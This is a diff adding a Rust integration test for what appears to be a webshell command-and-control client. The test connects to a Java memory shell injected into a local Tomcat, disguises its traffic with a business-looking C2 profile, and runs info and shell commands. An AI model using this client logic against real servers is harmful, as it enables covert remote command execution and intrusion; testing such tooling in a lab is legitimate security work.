@@ -391,3 +391,71 @@ async fn wsnext_v2_live_tomcat() {
 
     println!("ALL WSNEXT V2 LIVE TESTS PASSED");
 }
+
+#[tokio::test]
+#[ignore = "requires local Tomcat with a generated Java memshell injected"]
+async fn wsnext_profile_memshell_live_tomcat() {
+    let url = std::env::var("WSNET_MEMSHELL_URL")
+        .unwrap_or_else(|_| "http://127.0.0.1:8080/api/report/export/pdf".into());
+    let profile_path = std::env::var("WSNET_MEMSHELL_PROFILE")
+        .unwrap_or_else(|_| "assets/profiles/business/biz_report_pdf.yaml".into());
+    let yaml = std::fs::read_to_string(&profile_path).expect("read profile yaml");
+    let c2 = Arc::new(ws_traffic::C2Profile::parse("live", &yaml).expect("parse profile"));
+    let shell = ShellProfile {
+        id: "memshell-live".into(),
+        url: url.clone(),
+        runtime: ws_core::model::RuntimeKind::Java,
+        payload: "wsnext".into(),
+        cryption: "xor".into(),
+        auth: ShellAuth {
+            password: "any".into(),
+            secret_key: "any".into(),
+            runtime_key: String::new(),
+        },
+        timeouts: ws_core::model::Timeouts {
+            connect_ms: 5000,
+            read_ms: 15000,
+        },
+        ..Default::default()
+    };
+    let codec: Arc<dyn ws_traffic::TrafficCodec> =
+        Arc::new(ws_traffic::ProfileCodec::new(c2.clone()));
+    let cfg = HttpClientConfig::from_profile(&shell);
+    let headers = shell.default_request_headers();
+    let channel: Arc<dyn RequestChannel> = Arc::new(
+        ws_transport::ProfileChannel::new_with_bind_key(
+            c2,
+            url,
+            cfg,
+            headers,
+            &shell.auth.password,
+        )
+        .expect("channel"),
+    );
+    let client = ShellClient::new(shell, codec, channel);
+    let driver = WsDriver::new();
+
+    let info = driver
+        .execute(&client, Operation::Info)
+        .await
+        .expect("info");
+    println!("MEMSHELL INFO: {info:?}");
+    assert!(matches!(info, OperationResult::Basic(_)));
+
+    let cmd = driver
+        .execute(
+            &client,
+            Operation::Cmd {
+                command: "echo memshell-live-ok".into(),
+            },
+        )
+        .await
+        .expect("cmd");
+    println!("MEMSHELL CMD: {cmd:?}");
+    match cmd {
+        OperationResult::Cmd { stdout, .. } => {
+            assert!(stdout.contains("memshell-live-ok"), "stdout={stdout:?}")
+        }
+        other => panic!("unexpected cmd result: {other:?}"),
+    }
+}
